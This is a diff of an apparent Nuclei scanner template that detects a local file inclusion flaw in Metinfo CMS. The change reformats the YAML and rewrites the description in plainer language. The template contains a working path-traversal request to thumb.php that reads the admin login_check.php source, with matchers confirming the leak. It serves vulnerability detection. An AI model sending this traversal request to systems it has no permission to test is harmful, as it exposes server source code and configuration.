@@ -4,9 +4,9 @@ info:
   name: Metinfo - Local File Inclusion
   author: ritikchaddha
   severity: high
-  description: Metinfo is susceptible to local file inclusion.
+  description: The Metinfo system allows unauthorized access to internal server files. This could expose sensitive information or system configurations, increasing the risk of a security breach. The IT team should investigate and update the Metinfo system.
   reference:
-    - https://paper.seebug.org/676/
+  - https://paper.seebug.org/676/
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N
     cvss-score: 8.6
@@ -16,19 +16,19 @@ info:
   tags: cnvd2018,cnvd,metinfo,cvnd2018,lfi,vuln
 
 http:
-  - method: GET
-    path:
-      - '{{BaseURL}}/include/thumb.php?dir=http\..\admin\login\login_check.php'
+- method: GET
+  path:
+  - '{{BaseURL}}/include/thumb.php?dir=http\..\admin\login\login_check.php'
 
-    host-redirects: true
-    max-redirects: 2
+  host-redirects: true
+  max-redirects: 2
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - "<?php"
-          - "login_met_cookie($metinfo_admin_name);"
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - "<?php"
+    - "login_met_cookie($metinfo_admin_name);"
+    condition: and
 # digest: 490a004630440220355b8b9a858cbe7d2332a037563a7d4710e4837de8b9eefee8429267b0e904f202205a167c0ec395423393be593886541e50268ab496ee1273a1c6fa389abc03c3db:922c64590222798bb761d5b6d8e72950
